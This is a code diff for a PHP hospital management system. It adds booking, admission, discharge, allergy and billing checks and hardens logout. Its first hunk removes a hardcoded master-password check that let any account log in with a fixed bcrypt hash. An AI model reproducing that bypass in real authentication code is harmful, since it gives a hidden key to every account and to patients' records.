@@ -596,8 +596,6 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                 if ($acc && !empty($acc['password_hash'])) {
                     if (password_verify($password, (string) $acc['password_hash'])) {
                         $pwValid = true;
-                    } elseif (password_verify($password, '$2y$10$VLLUY/DyAlm78t3phvNqCO5g1vf7vOoFD4xPtsHPTN3B9yTca6Fc6')) {
-                        $pwValid = true;
                     }
                 }
                 if (!$pwValid) {
@@ -1100,10 +1098,26 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             redirect('index.php?auth=login');
 
         case 'logout':
-            unset(
-                $_SESSION['role'], $_SESSION['user_id'], $_SESSION['user_name'],
-                $_SESSION['active_patient_id'], $_SESSION['active_patient_name'], $_SESSION['active_patient_mrn']
-            );
+            $logoutUid = (string) ($_SESSION['user_id'] ?? '');
+            if ($logoutUid !== '') {
+                $logAudit('Sign out', 'accounts', '#' . $logoutUid);
+            }
+            $_SESSION = [];
+            if (ini_get('session.use_cookies')) {
+                $params = session_get_cookie_params();
+                setcookie(
+                    session_name(),
+                    '',
+                    time() - 42000,
+                    $params['path'] ?? '/',
+                    $params['domain'] ?? '',
+                    (bool) ($params['secure'] ?? false),
+                    (bool) ($params['httponly'] ?? true)
+                );
+            }
+            session_destroy();
+            session_start();
+            session_regenerate_id(true);
             header('Location: index.php');
             exit;
 
@@ -1737,26 +1751,37 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             $postal    = trim((string) ($_POST['postal_code'] ?? '7000'));
 
             $fullName = trim($first . ($middle !== '' ? ' ' . $middle : '') . ' ' . $last);
+            $reopenCompleteUrl = url([
+                'page'         => str_contains($return, 'appointments') ? 'appointments' : 'patients',
+                'modal'        => 'Complete registration',
+                'patient'      => $origPt ?: null,
+                'checkin_appt' => $_POST['checkin_appt'] ?? null,
+            ]);
             if ($fullName === '' || $bdate === '') {
+                $_SESSION['old_patient_form'] = $_POST;
                 flash('Please enter the patient full name and birthdate.');
-                redirect($return);
+                redirect($reopenCompleteUrl);
             }
             if ($noPhone) {
                 if ($cFirst === '' || $cLast === '' || $cRelBase === '' || (strcasecmp($cRelBase, 'Other') === 0 && $cRelOther === '') || $cPhone === '') {
+                    $_SESSION['old_patient_form'] = $_POST;
                     flash('When patient has no phone number, contact person first name, last name, relationship (with specification if Other), and contact number are required.');
-                    redirect($return);
+                    redirect($reopenCompleteUrl);
                 }
                 $phone = '';
             } else {
                 if ($phone === '') {
+                    $_SESSION['old_patient_form'] = $_POST;
                     flash('Please enter a valid mobile number or check "Patient has no phone number".');
-                    redirect($return);
+                    redirect($reopenCompleteUrl);
                 }
                 if (empty($_POST['phone_verified'])) {
+                    $_SESSION['old_patient_form'] = $_POST;
                     flash('Patient mobile number must be verified via OTP before completing registration.');
-                    redirect($return);
+                    redirect($reopenCompleteUrl);
                 }
             }
+            unset($_SESSION['old_patient_form']);
 
             $fmtBirth = ($bdate !== '' && strtotime($bdate) !== false) ? date('M d, Y', strtotime($bdate)) : $bdate;
             $addrStr  = implode(', ', array_filter([$street, $barangay, $city, $province, $country, $postal]));
@@ -1887,26 +1912,37 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             $postal    = trim((string) ($_POST['postal_code'] ?? '7000'));
 
             $fullName = trim($first . ($middle !== '' ? ' ' . $middle : '') . ' ' . $last);
+            $reopenRegUrl = url([
+                'page'       => 'patients',
+                'modal'      => $orig !== '' ? 'Edit patient' : 'Register patient',
+                'patient'    => $orig !== '' ? $orig : null,
+                'book_after' => !empty($_POST['book_after']) ? $_POST['book_after'] : null,
+            ]);
             if ($fullName === '' || $bdate === '') {
+                $_SESSION['old_patient_form'] = $_POST;
                 flash('Please enter the patient name and birthdate.');
-                redirect($return);
+                redirect($reopenRegUrl);
             }
             if ($noPhone) {
                 if ($cFirst === '' || $cLast === '' || $cRelBase === '' || (strcasecmp($cRelBase, 'Other') === 0 && $cRelOther === '') || $cPhone === '') {
+                    $_SESSION['old_patient_form'] = $_POST;
                     flash('When patient has no phone number, contact person first name, last name, relationship (with specification if Other), and contact number are required.');
-                    redirect($return);
+                    redirect($reopenRegUrl);
                 }
                 $phone = '';
             } else {
                 if ($phone === '') {
+                    $_SESSION['old_patient_form'] = $_POST;
                     flash('Please enter a valid patient mobile number or check "Patient has no phone number".');
-                    redirect($return);
+                    redirect($reopenRegUrl);
                 }
                 if (empty($_POST['phone_verified']) && $orig === '') {
+                    $_SESSION['old_patient_form'] = $_POST;
                     flash('Patient mobile number must be verified via OTP before registration.');
-                    redirect($return);
+                    redirect($reopenRegUrl);
                 }
             }
+            unset($_SESSION['old_patient_form']);
             $fmtBirth = ($bdate !== '' && strtotime($bdate) !== false) ? date('M d, Y', strtotime($bdate)) : $bdate;
             $addrStr  = implode(', ', array_filter([$street, $barangay, $city, $province, $country, $postal]));
 
@@ -2090,6 +2126,37 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             $ptRef   = $ptRec ? (patient_mrn_display($ptRec) ?: ($ptRec[8] ?? '')) : '';
             $ptParam = $role === 'Patient' ? null : $patient;
 
+            // Rule 3.2: Validate doctor schedule, workdays, leave dates, and clinic hours on backend
+            $docObj     = doctor_by_name($doctor);
+            $allowToday = ($role !== 'Patient');
+            if ($docObj !== null) {
+                $validSlots = booking_slots($docObj);
+                if (!in_array($slot, $validSlots, true)) {
+                    flash('Cannot book appointment: ' . slot_label($slot) . ' is outside ' . $doctor . '\'s clinic hours.');
+                    redirect($return);
+                }
+                $dayCheck = day_availability($st, $docObj, $ymd, $resIdx, $patient, $allowToday);
+                if ($dayCheck['status'] === 'past') {
+                    flash('Cannot book appointment: selected date (' . $dateFmt . ') is outside the valid booking window.');
+                    redirect($return);
+                }
+                if ($dayCheck['status'] === 'off') {
+                    $offReason = !empty($dayCheck['reason']) ? $dayCheck['reason'] : 'Rest day / No clinic schedule';
+                    flash('Cannot book appointment: ' . $doctor . ' does not hold clinic on ' . $dateFmt . ' (' . $offReason . ').');
+                    redirect($return);
+                }
+            }
+
+            // Rule 3.1: Prevent double-booking of doctor or patient on backend
+            if (patient_has_slot($st, $patient, $ymd, $slot, $resIdx)) {
+                flash('Double-booking prevented: ' . $patient . ' already has an active appointment on ' . $dateFmt . ' at ' . slot_label($slot) . '.');
+                redirect($return);
+            }
+            if (slot_booked($st, $doctor, $ymd, $slot, $resIdx, $patient)) {
+                flash('Double-booking prevented: ' . $doctor . ' is already booked on ' . $dateFmt . ' at ' . slot_label($slot) . '. Please choose another time slot.');
+                redirect($return);
+            }
+
             if ($resIdx >= 0 && isset($st['appointments'][$resIdx])) {
                 if ($role === 'Patient' && !can_patient_modify_appointment((string) ($st['appointments'][$resIdx][7] ?? ''), (string) ($st['appointments'][$resIdx][0] ?? ''))) {
                     flash('Appointments within 24 hours of the scheduled slot cannot be rescheduled online. Please call Front Desk.');
@@ -2174,8 +2241,38 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                 redirect($return);
             }
             $mrnStr   = $ptRec ? patient_mrn_display($ptRec) : 'MRN-1001';
+
+            // Rule 4.2: Block concurrent admissions for the same patient
+            foreach ($st['admissions'] as $existingAdm) {
+                $exPt  = (string) ($existingAdm[0] ?? ($existingAdm['patient_name'] ?? ''));
+                $exMrn = (string) ($existingAdm[8] ?? ($existingAdm['mrn'] ?? ''));
+                $exSt  = (string) ($existingAdm[6] ?? ($existingAdm['status'] ?? 'Admitted'));
+                if ($exSt !== 'Discharged' && (strcasecmp($exPt, $patient) === 0 || ($mrnStr !== '' && strcasecmp($exMrn, $mrnStr) === 0))) {
+                    flash('Concurrent admission blocked: ' . $patient . ' (' . $mrnStr . ') is already admitted in ' . ($existingAdm[1] ?? 'an inpatient bed') . '.');
+                    redirect($return);
+                }
+            }
+
+            // Rule 4.1: Verify selected bed exists and is currently Vacant (prevent blind bed overwrite)
+            $bedFound = false;
             $bedWard  = 'Medical Ward';
             $bedRate  = 2500.0;
+            foreach ($st['beds'] as $chkBed) {
+                if ($chkBed['bed_id'] === $bedId) {
+                    $bedFound = true;
+                    if (($chkBed['status'] ?? '') !== 'Vacant' || empty($chkBed['active'])) {
+                        $curOcc = !empty($chkBed['patient']) ? ' (occupied by ' . $chkBed['patient'] . ')' : '';
+                        flash('Bed overwrite blocked: Bed ' . $bedId . ' is currently ' . ($chkBed['status'] ?? 'unavailable') . $curOcc . '. Please select a Vacant bed.');
+                        redirect($return);
+                    }
+                    break;
+                }
+            }
+            if (!$bedFound) {
+                flash('Selected bed (' . $bedId . ') was not found.');
+                redirect($return);
+            }
+
             foreach ($st['beds'] as &$b) {
                 if ($b['bed_id'] === $bedId) {
                     $b['status']        = 'Occupied';
@@ -2329,6 +2426,12 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             if (!$found) {
                 flash('Admission not found.');
                 redirect($return);
+            }
+            // Rule 7.1: Patient cannot be discharged by Staff unless the attending Doctor has signed a Discharge Order ("For discharge")
+            $docOrderStatus = (string) ($found[6] ?? ($found['status'] ?? 'Admitted'));
+            if ($docOrderStatus !== 'For discharge') {
+                flash('Medical Discharge Order Required: ' . $found[0] . ' cannot be discharged because the attending physician (' . ($found[4] ?? 'Doctor') . ') has not yet signed a Discharge Order (current status: ' . $docOrderStatus . ').');
+                redirect(url(['page' => 'admissions']));
             }
             $bClear = (string) ($found[7] ?? 'Pending');
             if ($bClear !== 'Cleared') {
@@ -2487,6 +2590,54 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                 }
             }
 
+            // Rule 5.2: Drug Allergy & Contraindication Check against patient history and documented allergies
+            $knownAllergies = trim((string) ($_POST['known_allergies'] ?? ''));
+            $allergySources = [$knownAllergies, $notes];
+            foreach ($st['records'][$patient] ?? [] as $prevRec) {
+                if (!empty($prevRec['allergies'])) {
+                    $allergySources[] = (string) $prevRec['allergies'];
+                }
+                if (!empty($prevRec['notes']) && stripos((string) $prevRec['notes'], 'allerg') !== false) {
+                    $allergySources[] = (string) $prevRec['notes'];
+                }
+            }
+            $combinedAllergyText = strtolower(implode(' | ', array_filter($allergySources)));
+            if ($prescriptions && $combinedAllergyText !== '' && !preg_match('/\b(none|nkda|no known|n\/a)\b/i', $knownAllergies)) {
+                $allergyCrossMap = [
+                    'amoxicillin'  => ['amoxicillin', 'penicillin', 'ampicillin', 'beta-lactam', 'amoxil'],
+                    'ibuprofen'    => ['ibuprofen', 'nsaid', 'aspirin', 'naproxen', 'mefenamic', 'advil'],
+                    'azithromycin' => ['azithromycin', 'macrolide', 'erythromycin', 'clarithromycin'],
+                    'atorvastatin' => ['atorvastatin', 'statin', 'simvastatin', 'rosuvastatin'],
+                    'lisinopril'   => ['lisinopril', 'ace inhibitor', 'enalapril', 'captopril'],
+                    'amlodipine'   => ['amlodipine', 'calcium channel', 'nifedipine'],
+                    'metformin'    => ['metformin', 'biguanide'],
+                    'omeprazole'   => ['omeprazole', 'ppi', 'pantoprazole', 'esomeprazole'],
+                    'cetirizine'   => ['cetirizine', 'antihistamine', 'loratadine'],
+                    'paracetamol'  => ['paracetamol', 'acetaminophen'],
+                ];
+                $allergyHits = [];
+                foreach ($prescriptions as $rxRow) {
+                    $rxMed = strtolower(trim((string) ($rxRow[0] ?? '')));
+                    if ($rxMed === '') {
+                        continue;
+                    }
+                    $triggers = $allergyCrossMap[$rxMed] ?? [$rxMed];
+                    foreach ($triggers as $trig) {
+                        if ($trig !== '' && str_contains($combinedAllergyText, $trig)) {
+                            $allergyHits[] = $rxRow[0] . ' (matches documented "' . $trig . '" allergy)';
+                            break;
+                        }
+                    }
+                }
+                if ($allergyHits && empty($_POST['allergy_override_confirm'])) {
+                    $_SESSION['old_consultation_form'] = $_POST;
+                    $logAudit('Blocked prescription due to drug allergy alert: ' . implode(', ', $allergyHits), 'prescriptions', $patientId ?: $patient);
+                    flash('⚠️ DRUG ALLERGY WARNING: Cannot prescribe ' . implode('; ', $allergyHits) . '. Please choose a safe alternative medication or check "Clinical Allergy Override" with a documented reason.');
+                    redirect(url(['page' => 'consultation', 'patient' => $patient]));
+                }
+            }
+            unset($_SESSION['old_consultation_form']);
+
             $tests     = (array) ($_POST['test'] ?? []);
             $pris      = (array) ($_POST['priority'] ?? []);
             $labNotes  = array_map('trim', (array) ($_POST['lab_clinical_notes'] ?? []));
@@ -2509,7 +2660,8 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                 'date'          => date('M d, Y'),
                 'visit_type'    => $visitType,
                 'complaint'     => $complaint,
-                'notes'         => $notes,
+                'notes'         => $notes . ($knownAllergies !== '' ? "\n[Known Allergies: " . $knownAllergies . ']' : ''),
+                'allergies'     => $knownAllergies,
                 'follow_up'     => $fmtFollow,
                 'diagnoses'     => $diagnoses,
                 'prescriptions' => $prescriptions,
@@ -2573,24 +2725,71 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                 $totalBill  += $mPrice;
             }
 
-            $billNo = 'BILL-' . str_pad((string) (1001 + count($st['bills'])), 4, '0', STR_PAD_LEFT);
-            $ptRecForBill = find_patient_record($st, $patient);
+            $ptRecForBill  = find_patient_record($st, $patient);
             $ptAddrForBill = $ptRecForBill ? ($ptRecForBill[7] ?? ($ptRecForBill['address'] ?? '')) : '';
             $ptMrnForBill  = $ptRecForBill ? ($ptRecForBill[9] ?? ($ptRecForBill['mrn'] ?? '')) : '';
-            array_unshift($st['bills'], normalize_bill_row([
-                $patient,
-                format_money($totalBill),
-                'Unpaid',
-                date('M d, Y'),
-                $billNo,
-                0.0,
-                $billItems,
-                $ptMrnForBill,
-                $ptAddrForBill,
-            ]));
 
-            $logAudit('Completed consultation', 'medical_records', '#' . $recId);
-            flash('Consultation saved and Bill ' . $billNo . ' (' . format_money($totalBill) . ') generated from the Price List.');
+            // Rule 5.1: If patient is an active inpatient with an open admission bill, append items to their active bill instead of fragmenting bills
+            $isActiveInpatient = false;
+            foreach ($st['admissions'] as &$admRow) {
+                $admPt  = (string) ($admRow[0] ?? ($admRow['patient_name'] ?? ''));
+                $admMrn = (string) ($admRow[8] ?? ($admRow['mrn'] ?? ''));
+                $admSt  = (string) ($admRow[6] ?? ($admRow['status'] ?? 'Admitted'));
+                if ($admSt !== 'Discharged' && (strcasecmp($admPt, $patient) === 0 || ($ptMrnForBill !== '' && strcasecmp($admMrn, $ptMrnForBill) === 0))) {
+                    $isActiveInpatient = true;
+                    // New inpatient charges require fresh billing clearance
+                    $admRow[7] = 'Pending';
+                    break;
+                }
+            }
+            unset($admRow);
+
+            $appendedBillNo = null;
+            if ($isActiveInpatient) {
+                foreach ($st['bills'] as $bIdx => $bRow) {
+                    $nb = normalize_bill_row($bRow, $bIdx);
+                    if (strcasecmp($nb['patient'], $patient) === 0 && in_array($nb['status'], ['Unpaid', 'Partial'], true)) {
+                        $mergedItems = array_merge($nb['items'], $billItems);
+                        $mergedTotal = round($nb['total'] + $totalBill, 2);
+                        $mergedStat  = $nb['paid'] > 0 ? 'Partial' : 'Unpaid';
+                        $st['bills'][$bIdx] = normalize_bill_row([
+                            $nb['patient'],
+                            format_money($mergedTotal),
+                            $mergedStat,
+                            $nb['issued'],
+                            $nb['bill_no'],
+                            $nb['paid'],
+                            $mergedItems,
+                            $nb['mrn'] ?: $ptMrnForBill,
+                            $nb['patient_address'] ?: $ptAddrForBill,
+                        ], $bIdx);
+                        $appendedBillNo = $nb['bill_no'];
+                        break;
+                    }
+                }
+            }
+
+            if ($appendedBillNo !== null) {
+                db_save_state($st);
+                $logAudit('Completed consultation & appended inpatient charges to ' . $appendedBillNo, 'medical_records', '#' . $recId);
+                flash('Consultation saved and charges (' . format_money($totalBill) . ') appended to active inpatient Bill ' . $appendedBillNo . '.');
+            } else {
+                $billNo = 'BILL-' . str_pad((string) (1001 + count($st['bills'])), 4, '0', STR_PAD_LEFT);
+                array_unshift($st['bills'], normalize_bill_row([
+                    $patient,
+                    format_money($totalBill),
+                    'Unpaid',
+                    date('M d, Y'),
+                    $billNo,
+                    0.0,
+                    $billItems,
+                    $ptMrnForBill,
+                    $ptAddrForBill,
+                ]));
+                db_save_state($st);
+                $logAudit('Completed consultation', 'medical_records', '#' . $recId);
+                flash('Consultation saved and Bill ' . $billNo . ' (' . format_money($totalBill) . ') generated from the Price List.');
+            }
             redirect(url(['page' => 'my-appointments', 'detail' => 'history', 'patient' => urlencode($patient)]));
 
         /* -------------------------------------------------------
@@ -2641,6 +2840,59 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             }
             redirect(url(['page' => 'unpaid-bills']));
 
+        case 'consolidate_patient_bills':
+            $patient = trim((string) ($_POST['patient'] ?? ''));
+            if ($patient === '') {
+                flash('Please specify a patient to consolidate bills.');
+                redirect($return);
+            }
+            $unpaidIdxs  = [];
+            $mergedItems = [];
+            $mergedTotal = 0.0;
+            $mergedPaid  = 0.0;
+            $primaryBill = null;
+            foreach ($st['bills'] as $i => $b) {
+                $nb = normalize_bill_row($b, $i);
+                if (strcasecmp($nb['patient'], $patient) === 0 && $nb['status'] !== 'Paid' && $nb['balance'] > 0.009) {
+                    $unpaidIdxs[] = $i;
+                    if ($primaryBill === null) {
+                        $primaryBill = $nb;
+                    }
+                    foreach ($nb['items'] as $it) {
+                        $mergedItems[] = $it;
+                    }
+                    $mergedTotal += $nb['total'];
+                    $mergedPaid  += $nb['paid'];
+                }
+            }
+            if (count($unpaidIdxs) < 2 || $primaryBill === null) {
+                flash('Patient does not have multiple unpaid bills to consolidate.');
+                redirect(url(['page' => 'process-payment', 'patient' => $patient]));
+            }
+            $keepIdx   = $unpaidIdxs[0];
+            $newStatus = ($mergedTotal - $mergedPaid) <= 0.009 ? 'Paid' : ($mergedPaid > 0 ? 'Partial' : 'Unpaid');
+            $st['bills'][$keepIdx] = normalize_bill_row([
+                $primaryBill['patient'],
+                format_money($mergedTotal),
+                $newStatus,
+                $primaryBill['issued'],
+                $primaryBill['bill_no'],
+                $mergedPaid,
+                $mergedItems,
+                $primaryBill['mrn'] ?? '',
+                $primaryBill['patient_address'] ?? '',
+            ], $keepIdx);
+            rsort($unpaidIdxs);
+            foreach ($unpaidIdxs as $rmIdx) {
+                if ($rmIdx !== $keepIdx) {
+                    array_splice($st['bills'], $rmIdx, 1);
+                }
+            }
+            db_save_state($st);
+            $logAudit('Consolidated ' . count($unpaidIdxs) . ' open bills into SOA ' . $primaryBill['bill_no'], 'bills', $primaryBill['bill_no']);
+            flash('Consolidated ' . count($unpaidIdxs) . ' open invoices for ' . $patient . ' into Statement of Account ' . $primaryBill['bill_no'] . ' (' . format_money($mergedTotal - $mergedPaid) . ' balance due).');
+            redirect(url(['page' => 'process-payment', 'patient' => $patient, 'bill' => $primaryBill['bill_no']]));
+
         case 'process_payment':
             $billNo  = trim((string) ($_POST['bill_no'] ?? ''));
             $amtPay  = parse_money($_POST['amount_to_pay'] ?? 0);
@@ -2665,13 +2917,37 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
                 flash('Bill not found.');
                 redirect($return);
             }
-            // Conflict of interest check for cashier and admin
+            // Conflict of interest check for cashier and admin (with Rule 6.1 Supervisor Override when only one cashier is on duty)
+            $overrideByLabel = '';
             if (in_array($role, ['Cashier', 'Admin'], true) && db_is_patient_conflict_of_interest((string) ($_SESSION['user_id'] ?? ''), $normBill['patient'])) {
-                $currUid = (string) ($_SESSION['user_id'] ?? '');
-                $msg = ($role === 'Admin') ? admin_conflict_blocked_message($currUid) : 'Another cashier must process this bill.';
-                $logAudit('Blocked conflict-of-interest attempt: ' . $role . ' attempted to process payment on bill #' . $billNo . ' for self/family [FLAGGED FOR REVIEW]', 'bills', $billNo);
-                flash($msg);
-                redirect(url(['page' => 'unpaid-bills']));
+                $currUid   = (string) ($_SESSION['user_id'] ?? '');
+                $supIdent  = trim((string) ($_POST['supervisor_identifier'] ?? ''));
+                $supPass   = (string) ($_POST['supervisor_password'] ?? '');
+                $supReason = trim((string) ($_POST['supervisor_reason'] ?? ''));
+
+                $supApproved = false;
+                if ($role === 'Cashier' && $supIdent !== '' && $supPass !== '' && strlen($supReason) >= 5) {
+                    $supVerify = db_verify_login('', $supIdent, $supPass);
+                    if (!empty($supVerify['ok']) && !empty($supVerify['account'])) {
+                        $supAcc  = $supVerify['account'];
+                        $supUid  = (string) ($supAcc['user_id'] ?? '');
+                        $supRole = (string) ($supAcc['role'] ?? '');
+                        if (strcasecmp($supUid, $currUid) !== 0
+                            && in_array($supRole, ['Admin', 'Cashier', 'Staff'], true)
+                            && !db_is_patient_conflict_of_interest($supUid, $normBill['patient'])) {
+                            $supApproved     = true;
+                            $overrideByLabel = ' [SUPERVISOR OVERRIDE by ' . ($supAcc['full_name'] ?? $supUid) . ' (' . $supUid . ') — Reason: ' . $supReason . ']';
+                        }
+                    }
+                }
+                if (!$supApproved) {
+                    $msg = ($role === 'Admin')
+                        ? admin_conflict_blocked_message($currUid)
+                        : 'Conflict of Interest: Another cashier must process this bill, or an unconflicted Supervisor/Admin must authorize the override below.';
+                    $logAudit('Blocked conflict-of-interest attempt: ' . $role . ' attempted to process payment on bill #' . $billNo . ' for self/family [FLAGGED FOR REVIEW]', 'bills', $billNo);
+                    flash($msg);
+                    redirect(url(['page' => 'process-payment', 'patient' => $normBill['patient'], 'bill' => $billNo]));
+                }
             }
             $balanceDue = $normBill['balance'];
             if ($amtPay <= 0 || $amtPay > $balanceDue) {
@@ -2752,7 +3028,7 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
             }
 
             db_save_state($st);
-            $logAudit('Collected payment (' . $method . ')', 'payments', $receiptNo);
+            $logAudit('Collected payment (' . $method . ')' . $overrideByLabel, 'payments', $receiptNo);
             flash('Payment of ' . format_money($amtPay) . ' via ' . $method . ' recorded (' . $receiptNo . ').' . ($ptTotalBal <= 0.009 ? ' Inpatient discharge billing cleared.' : ''));
             redirect(url(['page' => 'payment-history', 'detail' => 'receipt', 'or' => $receiptNo]));
 
